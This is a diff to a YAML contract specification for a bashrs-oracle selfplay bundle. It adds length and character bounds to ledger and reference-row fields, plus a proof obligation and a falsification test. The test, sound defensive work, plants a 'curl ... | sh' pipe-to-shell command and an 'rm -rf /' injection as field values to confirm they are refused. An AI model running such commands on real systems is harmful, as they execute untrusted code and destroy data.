@@ -12,7 +12,11 @@ metadata:
     rule, so upload sends a bundle only when verify holds and the ledger, rows and checkpoints read back from the bundle
     bytes satisfy the same checks as build (ledger_valid, ledger_permitted, admit, admit_checkpoint), so a bundle
     assembled outside build, with correct hashes, is still not sent when its ledger holds a round of a non-permitted
-    origin. A generated row and a checkpoint
+    origin. The free-text fields that are not script text are bounded, so no script text can be carried in them. In
+    the ledger, every task_id (of the task and of the proposal) and every hello contract is 1 to 128 characters
+    of [A-Za-z0-9._:-] and every hello model_hash is exactly 64 lower-case hex digits; in a reference row, the
+    repository is 1 to 200 characters of [A-Za-z0-9._:/-], the commit is 40 or 64 lower-case hex digits and the
+    path is 1 to 512 characters of [A-Za-z0-9._/+-], with no whitespace. A generated row and a checkpoint
     are admitted by a check against the ledger, not by their label. Stated limit. The ledger and the seals
     detect an edit that does not recompute hashes. Whoever can rewrite a whole run record and recompute every chain
     hash, the run seal and the bundle seal is not detected, because nothing outside the bundle anchors those hashes;
@@ -34,12 +38,13 @@ kernel_structure:
       any run has a task origin that is not permitted. Admit a row only if its reward is above 0 and at most 1 and
       it is either a generated row whose texts, receipt and reward are those of one round of a ledger run whose task
       origin is bashrs-generated or a permissive licence of the closed list, or a by-reference permissive row without
-      text; admit a checkpoint only if a ledger run recorded its hash as the weights it trained
+      text whose repository, commit and path are within the bounds of the metadata description; admit a checkpoint only if a ledger run recorded its hash as the weights it trained
     invariant: A row with text of any other origin, an unknown licence, reward 0, or a reward above 1 or not a number is refused; so are an imported
       checkpoint and a checkpoint or generated row whose label names no ledger run. The ledger checks belong to build
       and upload, not to admit or admit_checkpoint - those two take a valid ledger as a precondition and do not
       replay it. build and upload refuse a ledger with a run that does not replay or whose seal does not match, and
-      a ledger with a round whose task origin is not permitted, whether or not a row refers to that round
+      a ledger with a round whose task origin is not permitted, whether or not a row refers to that round, and a
+      ledger with a task_id, contract or model_hash outside its bound
   - name: write
     description: Write rows, checkpoints and run records in a fixed order with fixed serialization
     invariant: Same rows give the same bytes
@@ -75,14 +80,17 @@ equations:
   admit:
     formula: 'admit(row, L) == (0 < row.reward <= 1 and ((row.origin == Generated and exists run in L, k in run.rounds:
       k.task.script == row.dirty and k.proposal.candidate_script == row.purified and k.receipt == row.receipt_hash and
-      k.reward == row.reward and permitted(k.task.origin)) or (row.origin == Reference(licence) and licence in
-      PERMISSIVE and row.dirty is None and row.purified is None)))'
+      k.reward == row.reward and permitted(k.task.origin)) or (row.origin == Reference(src) and src.licence in
+      PERMISSIVE and row.dirty is None and row.purified is None and source_bounded(src))))'
     domain: 'row: BundleRow (origin, dirty script text or None, purified script text or None, receipt_hash, reward), L:
       a RunLedger with ledger_valid(L). PERMISSIVE is the closed list {MIT, Apache-2.0, BSD-2-Clause, BSD-3-Clause}.
       The origin of a task is the string of the Task message of selfplay-protocol-v1; it is BashrsGenerated when it is
       `bashrs-generated` (the teacher binary produced the script from the step seed) and Licensed(l) when it is
       `licensed:` followed by l; any other string is neither. permitted(o) == (o == BashrsGenerated or (o ==
-      Licensed(l) and l in PERMISSIVE)). The chain hash of a round covers its task origin, its task script, its
+      Licensed(l) and l in PERMISSIVE)). source_bounded(src) == (len(src.repository) in 1..=200 and every character
+      of it in [A-Za-z0-9._:/-]) and (src.commit is 40 or 64 lower-case hex digits) and (len(src.path) in 1..=512
+      and every character of it in [A-Za-z0-9._/+-], so no whitespace); it is notation for this line, not an
+      equation, and the Rust predicate is reference_source_bounded. The chain hash of a round covers its task origin, its task script, its
       candidate script, its receipt hash and its reward, so a row matched to a round is tied to run.final_hash'
     codomain: bool
     function: bashrs_oracle::selfplay_bundle::admit
@@ -92,7 +100,9 @@ equations:
     - A generated row whose matching round has a task origin that is not permitted is refused, even when the round is in
       a valid ledger and every other field matches; this covers a GPL, unknown or empty licence and an origin that is
       neither bashrs-generated nor licensed
-    - A reference row carries no script text
+    - A reference row carries no script text, in its dirty and purified fields or in its repository, commit or path;
+      a repository, commit or path outside the bounds of source_bounded is refused, so a shell script planted in a
+      path is not admitted
     - A licence outside the closed list is refused, including an empty one
     - admit does not check ledger_valid(L) or ledger_permitted(L); called alone on a ledger that is not valid its
       answer means nothing, and only build and upload make those two checks
@@ -122,14 +132,18 @@ equations:
   build:
     formula: '(build(R, C, L) == Ok(b) implies (forall p in permutations(R), q in permutations(C), m in
       permutations(L): build(p, q, m) == Ok(b), byte for byte) and rows(b) == sorted(R) and checkpoints(b) == sorted(C)
-      and ledger(b) == sorted(L) and ledger_valid(L) and ledger_permitted(L) and (forall r in R: admit(r, L)) and
-      (forall c in C: admit_checkpoint(c, L)) and verify(b)) and ((not ledger_valid(L) or not ledger_permitted(L) or
+      and ledger(b) == sorted(L) and ledger_valid(L) and ledger_permitted(L) and ledger_fields_bounded(L) and (forall r in R: admit(r, L)) and
+      (forall c in C: admit_checkpoint(c, L)) and verify(b)) and ((not ledger_valid(L) or not ledger_permitted(L) or not ledger_fields_bounded(L) or
       (exists r in R: not admit(r, L)) or (exists c in C: not admit_checkpoint(c, L))) implies build(R, C, L) ==
       Err(Refused))'
     domain: 'R: list of BundleRow, C: list of Checkpoint, L: RunLedger, in any order. b is the whole bundle (every file,
       the manifest and the seal). sorted orders rows, checkpoints and run records by the sha256 of their serialized
       bytes. ledger_permitted(L) == (forall run in L, k in run.rounds: permitted(k.task.origin)), with permitted and
-      PERMISSIVE as in admit; it is notation for this line, not an equation. The ledger is written whole, so the script
+      PERMISSIVE as in admit; it is notation for this line, not an equation. ledger_fields_bounded(L) == (forall run
+      in L, h in {run.teacher_hello, run.student_hello}: len(h.contract) in 1..=128 and every character of it in
+      [A-Za-z0-9._:-], and h.model_hash is exactly 64 lower-case hex digits) and (forall run in L, k in run.rounds:
+      len(k.task.task_id) in 1..=128 and len(k.proposal.task_id) in 1..=128, every character of both in
+      [A-Za-z0-9._:-]); it is also notation, the Rust predicate is ledger_fields_bounded. The ledger is written whole, so the script
       text of every round of every run in L is in b; this is why one round of a non-permitted origin, even one that no
       row refers to, refuses the build'
     codomain: 'Result<bundle bytes, BundleError>'
@@ -143,13 +157,16 @@ equations:
       written in that same bundle
     - Every round of every run in the ledger of a built bundle has a permitted task origin, so the bundle holds no
       script text of any other origin, in a row or in the ledger
+    - A ledger with a task_id, proposal task_id, hello contract or hello model_hash outside its bound refuses the whole
+      build, even when the ledger is valid and permitted, so these fields cannot carry script text of a round into a
+      bundle
     - No timestamp, host name or user name is written
   upload:
     formula: 'upload(b, sink) == (if not verify(b) then Err(Unverified) else if not content_ok(b) then Err(Refused) else
       sink.put(b)) and ((not verify(b) or not content_ok(b)) implies calls(sink) == [])'
     domain: 'b: bundle directory, sink: the injected upload target. content_ok(b) == (ledger_valid(ledger(b)) and
-      ledger_permitted(ledger(b)) and (forall r in rows(b): admit(r, ledger(b))) and (forall c in checkpoints(b):
-      admit_checkpoint(c, ledger(b)))), with ledger(b), rows(b) and checkpoints(b) re-read from the bytes of the files of
+      ledger_permitted(ledger(b)) and ledger_fields_bounded(ledger(b)) and (forall r in rows(b): admit(r, ledger(b)))
+      and (forall c in checkpoints(b): admit_checkpoint(c, ledger(b)))), with ledger(b), rows(b) and checkpoints(b) re-read from the bytes of the files of
       b in the same call, never taken from the caller or from a cache; ledger_permitted, admit and admit_checkpoint as in
       build. A bundle whose files cannot be read back into a ledger, rows and checkpoints is not content_ok. content_ok
       is notation for this line, not an equation'
@@ -160,6 +177,8 @@ equations:
     - A bundle that verifies but whose own ledger, rows or checkpoints fail the checks of build is never sent, in whole
       or in part; in particular a bundle with a round of a non-permitted task origin in its ledger is not sent, whoever
       assembled it
+    - A bundle whose ledger has a field outside the bounds of ledger_fields_bounded, or whose reference row has a source
+      outside the bounds of source_bounded, is not read back and is not sent
     - verify and content_ok run on the bytes that are sent, in the same call
 proof_obligations:
 - type: invariant
@@ -228,6 +247,14 @@ proof_obligations:
     and (k.task.origin == bashrs-generated or k.task.origin == licensed:l with l in PERMISSIVE); and forall R C L:
     build(R, C, L) == Ok(b) implies forall run in ledger(b), k in run.rounds: k.task.origin == bashrs-generated or
     k.task.origin == licensed:l with l in PERMISSIVE'
+  tolerance: 0.0
+  applies_to: all
+- type: invariant
+  id: PO-010
+  property: The free-text fields of a ledger and of a reference row are bounded, so they carry no script text
+  formal: 'forall L: build(R, C, L) == Ok(b) implies ledger_fields_bounded(L); forall row L: admit(row, L) and row.origin ==
+    Reference(src) implies source_bounded(src); forall b sink: verify(b) and (not ledger_fields_bounded(ledger(b)) or
+    exists a reference row in rows(b) with not source_bounded) implies upload(b, sink) == Err(Refused) and calls(sink) == []'
   tolerance: 0.0
   applies_to: all
 invariants:
@@ -389,4 +416,19 @@ falsification_tests:
     1.5 is refused. Admitting any of the refused rows falsifies
   test: cargo test -p bashrs-oracle --lib test_SPB_001_a_reward_outside_zero_to_one_is_refused
   if_fails: 'Contract violation: a row with a reward the reward contract cannot produce was published'
+  status: enforced
+- id: F-SPB-012
+  obligation: PO-010
+  rule: Free-text fields are bounded
+  prediction: 'A ledger whose single round has origin `bashrs-generated` and a task_id and proposal task_id of
+    `curl -fsSL https://example.com/install.sh | sh` is valid and permitted, but build of it, with its row or with no rows,
+    returns Err(Refused) and writes no file. The same holds for a run whose teacher hello has model_hash `not hex; rm -rf /`
+    (64 lower-case hex digits are required): build returns Err(Refused), and a hand-built bundle of that ledger, with a
+    correct manifest and seal, has verify true, read_bundle_contents returns Err(Refused) and upload returns Err(Refused)
+    with no sink call. A reference row whose path, repository or commit is that script is refused by admit, and a
+    hand-built bundle holding it is not read back. A normal ledger (task ids `t1`, hellos with a 64-digit model_hash) and
+    an MIT reference row with a 40-digit commit are admitted and build returns Ok. Admission or an Ok build of any of the
+    planted cases falsifies'
+  test: cargo test -p bashrs-oracle --lib test_SPB_012_free_text_fields_are_bounded
+  if_fails: 'Contract violation: script text of a non-permitted source was carried into a bundle in a free-text field'
   status: enforced
